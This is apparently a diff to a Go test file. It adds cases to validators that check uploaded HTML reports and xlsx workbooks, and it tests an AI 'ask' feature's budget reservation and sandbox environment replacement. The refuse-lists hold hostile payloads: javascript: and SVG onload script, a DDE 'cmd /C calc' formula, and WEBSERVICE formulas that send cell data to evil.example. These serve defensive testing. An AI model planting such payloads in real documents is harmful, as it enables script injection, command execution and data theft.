@@ -170,7 +170,8 @@ func TestReportPageRules(t *testing.T) {
 	ok := []string{
 		`<table><tr><td style="width:30%;background:#eee">x</td></tr></table>`,
 		`<svg viewBox="0 0 10 10"><path d="M0 0L10 10"/><text x="1" y="1">a</text></svg>`,
-		`<img src="data:image/svg+xml;base64,PHN2Zy8+">`,
+		`<img src="data:image/png;base64,AAAA">`,
+		`<svg><use xlink:href="#p1"/><path id="p1" clip-path="url(#c1)" d="M0 0"/></svg>`,
 		`<a href="#sec">jump</a><h2 id="sec">s</h2>`,
 		`<div style="background-image:url(data:image/png;base64,AAAA)">x</div>`,
 		`<meta charset="utf-8">`,
@@ -200,6 +201,16 @@ func TestReportPageRules(t *testing.T) {
 		`<svg><animate attributeName="href" to="javascript:alert(1)"/></svg>`,
 		`<link rel="stylesheet" href="https://evil.example/x.css">`,
 		`<video poster="https://evil.example/p.png"></video>`,
+		`<img src="data:image/svg+xml;base64,PHN2Zy8+">`,
+		`<noscript><a href="https://evil.example/">x</a></noscript>`,
+		`<svg><style><img src=https://evil.example/p.png></style></svg>`,
+		`<math><style>x</style></math>`,
+		`<svg><use href="data:image/svg+xml,&lt;svg onload=alert(1)&gt;"/></svg>`,
+		`<a href="data:image/png;base64,AAAA">x</a>`,
+		`<a href="data:text/html,hi">x</a>`,
+		`<video src="data:image/png;base64,AAAA"></video>`,
+		`<div style="background:url(data:image/svg+xml,abc)">x</div>`,
+		`<textarea><a href="https://evil.example">x</a></textarea>`,
 	}
 	for _, b := range ok {
 		if err := checkReportHTML(doc(b)); err != nil {
@@ -241,6 +252,14 @@ func TestOfficeRules(t *testing.T) {
 	if err := checkOffice("xlsx", officeWith(t, base(nil))); err != nil {
 		t.Fatalf("a plain sheet was refused: %v", err)
 	}
+	// A sheet named like "Added" or "Hidden" and a chart range are fine.
+	if err := checkOffice("xlsx", officeWith(t, base(map[string]string{
+		"xl/worksheets/sheet1.xml": `<worksheet><sheetData><row><c><f>SUM('Added Hidden'!A1:A3)</f></c></row></sheetData></worksheet>`,
+		"xl/charts/chart1.xml":     `<c:chartSpace xmlns:c="c"><c:f>'Summary'!$B$2:$B$9</c:f></c:chartSpace>`,
+		"xl/media/image1.png":      "png",
+	}))); err != nil {
+		t.Fatalf("a sheet with a chart was refused: %v", err)
+	}
 	bad := map[string]map[string]string{
 		"external rel":  {"xl/_rels/workbook.xml.rels": `<Relationships><Relationship Id="r9" Type="hyperlink" Target="https://evil.example" TargetMode="External"/></Relationships>`},
 		"embedding":     {"xl/embeddings/oleObject1.bin": "x"},
@@ -254,6 +273,14 @@ func TestOfficeRules(t *testing.T) {
 		"dde formula":   {"xl/worksheets/sheet1.xml": `<worksheet><sheetData><row><c><f>cmd|' /C calc'!A0</f></c></row></sheetData></worksheet>`},
 		"external book": {"xl/worksheets/sheet1.xml": `<worksheet><sheetData><row><c><f>[1]Sheet1!A1</f></c></row></sheetData></worksheet>`},
 		"dde link":      {"xl/externalLinks/externalLink1.xml": `<externalLink><ddeLink/></externalLink>`},
+		"defined name":  {"xl/workbook.xml": `<workbook><definedNames><definedName name="x">WEBSERVICE("https://evil.example/?d="&amp;Sheet1!A1)</definedName></definedNames></workbook>`},
+		"cond format":   {"xl/worksheets/sheet1.xml": `<worksheet><conditionalFormatting><cfRule type="expression"><formula>LEN(WEBSERVICE("https://evil.example"))&gt;0</formula></cfRule></conditionalFormatting></worksheet>`},
+		"validation":    {"xl/worksheets/sheet1.xml": `<worksheet><dataValidations><dataValidation><formula1>FILTERXML(A1,"//x")</formula1></dataValidation></dataValidations></worksheet>`},
+		"chart ref":     {"xl/charts/chart1.xml": `<c:chartSpace xmlns:c="c"><c:f>[1]Sheet1!$A$1:$A$3</c:f></c:chartSpace>`},
+		"renamed part":  {"xl/worksheets/sheet2.dat": `<worksheet/>`},
+		"no extension":  {"xl/worksheets/sheet2": `<worksheet/>`},
+		"link type":     {"[Content_Types].xml": `<Types><Override PartName="/xl/worksheets/sheet2.xml" ContentType="application/vnd.openxmlformats-officedocument.spreadsheetml.externalLink+xml"/></Types>`},
+		"odd type":      {"[Content_Types].xml": `<Types><Default Extension="xml" ContentType="application/x-msdownload"/></Types>`},
 	}
 	for name, extra := range bad {
 		if err := checkOffice("xlsx", officeWith(t, base(extra))); err == nil {
@@ -340,5 +367,68 @@ func TestAskAppToolsOffUntilAdminTurnsThemOn(t *testing.T) {
 	// Built-in tools and unknown bundles cannot be toggled.
 	if rec := w.admin.do("POST", "/ask/apps", url.Values{"csrf": {w.admin.csrf("/ask/apps")}, "install": {w.stack}, "bundle": {"kube"}, "on": {"1"}}); rec.Code != http.StatusNotFound {
 		t.Fatalf("kube toggled: %d", rec.Code)
+	}
+}
+
+func TestAskSpendReservesRunningTurns(t *testing.T) {
+	w := newAskWorld(t)
+	w.addKey()
+	w.setup(t)
+	now := w.e.clock.Now()
+	var acct int64
+	w.e.store.db.QueryRow(`SELECT account_id FROM memberships LIMIT 1`).Scan(&acct)
+	l := askLimits{TeamID: 1, AccountID: acct, Now: now, CapCents: 2 * askBudgetCents}
+	conv := askConv{ID: strings.Repeat("d1", 16), TeamID: 1, AccountID: acct, Title: "x", Want: "xlsx", CreatedAt: now, UpdatedAt: now}
+	if _, err := w.e.store.AddAskTurn(askTurn{ID: strings.Repeat("e1", 16), ConvID: conv.ID, Kind: "ask", Question: "q", StartedAt: now}, &conv, l); err != nil {
+		t.Fatal(err)
+	}
+	if spent, _ := w.e.store.AskTeamSpend(1, monthStart(now)); spent != askBudgetCents {
+		t.Fatalf("a running turn reserves %d", spent)
+	}
+	conv2 := askConv{ID: strings.Repeat("d2", 16), TeamID: 1, AccountID: acct, Title: "y", Want: "xlsx", CreatedAt: now, UpdatedAt: now}
+	if _, err := w.e.store.AddAskTurn(askTurn{ID: strings.Repeat("e2", 16), ConvID: conv2.ID, Kind: "ask", Question: "q", StartedAt: now}, &conv2, l); err != nil {
+		t.Fatal(err)
+	}
+	// Two answers under way fill a cap of two budgets: a third waits.
+	l.AccountID = acct + 1000
+	conv3 := askConv{ID: strings.Repeat("d3", 16), TeamID: 1, AccountID: acct, Title: "z", Want: "xlsx", CreatedAt: now, UpdatedAt: now}
+	_, err := w.e.store.AddAskTurn(askTurn{ID: strings.Repeat("e3", 16), ConvID: conv3.ID, Kind: "ask", Question: "q", StartedAt: now}, &conv3, l)
+	var le askLimitError
+	if !errorsAs(err, &le) || !strings.Contains(le.msg, "paused") {
+		t.Fatalf("over the reserved cap: %v", err)
+	}
+	// Settled: a finished turn counts its real cost.
+	w.e.store.db.Exec(`UPDATE ask_turns SET state = 'done', cost_cents = 40`)
+	if spent, _ := w.e.store.AskTeamSpend(1, monthStart(now)); spent != 80 {
+		t.Fatalf("settled spend %d", spent)
+	}
+}
+
+func TestAskResetupReplacesOpenEnvironment(t *testing.T) {
+	w := newAskWorld(t)
+	w.addKey()
+	w.setup(t)
+	ag, _ := w.e.store.AskAgent(1)
+	old := ag.EnvironmentID
+	// As if set up under config 1, whose sandbox reached package registries,
+	// with a conversation in it.
+	w.e.store.db.Exec(`UPDATE ask_agents SET config_version = 1`)
+	w.ma.script = []askStep{{events: []map[string]any{agentSays("Hi."), idle("end_turn")}}}
+	w.e.store.db.Exec(`UPDATE ask_agents SET config_version = ?`, askConfigVersion)
+	conv := ask(t, w.admin, "Repos?", "xlsx")
+	w.e.store.db.Exec(`UPDATE ask_agents SET config_version = 1`)
+	w.setup(t)
+	ag, _ = w.e.store.AskAgent(1)
+	if ag.EnvironmentID == old || w.ma.envs != 2 || len(w.ma.archived) != 1 || w.ma.archived[0] != old {
+		t.Fatalf("environment %s (was %s), %d made, archived %v", ag.EnvironmentID, old, w.ma.envs, w.ma.archived)
+	}
+	c, _ := w.e.store.askConvByID(conv)
+	if c.Closed == "" {
+		t.Fatal("a conversation in the old environment stayed open")
+	}
+	// A setup on a current config keeps its environment.
+	w.setup(t)
+	if w.ma.envs != 2 {
+		t.Fatalf("%d environments after a current setup", w.ma.envs)
 	}
 }
